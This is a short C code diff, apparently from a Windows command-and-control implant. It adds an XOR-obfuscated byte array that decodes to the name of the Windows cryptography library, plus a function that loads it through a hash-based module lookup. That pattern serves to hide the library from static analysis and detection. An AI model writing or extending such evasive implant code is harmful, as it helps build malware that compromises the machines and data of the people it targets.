@@ -230,6 +230,14 @@ static void *load_wide(const WCHAR *wide, size_t n) {
   return (void *)module;
 }
 
+static const uint8_t g_crypt32_name_xor[] = {0x39, 0x28, 0x23, 0x2a, 0x2e, 0x69,
+                                             0x68, 0x74, 0x3e, 0x36, 0x36};
+
+void *c2_win_load_crypt32(void) {
+  return c2_win_module_load_xor(C2_HASH_MOD_CRYPT32, g_crypt32_name_xor,
+                                sizeof(g_crypt32_name_xor), 0x5a);
+}
+
 void *c2_win_module_load_xor(uint32_t hash, const uint8_t *name, size_t len,
                              uint8_t key) {
   void *found = c2_win_module_find_hash(hash);
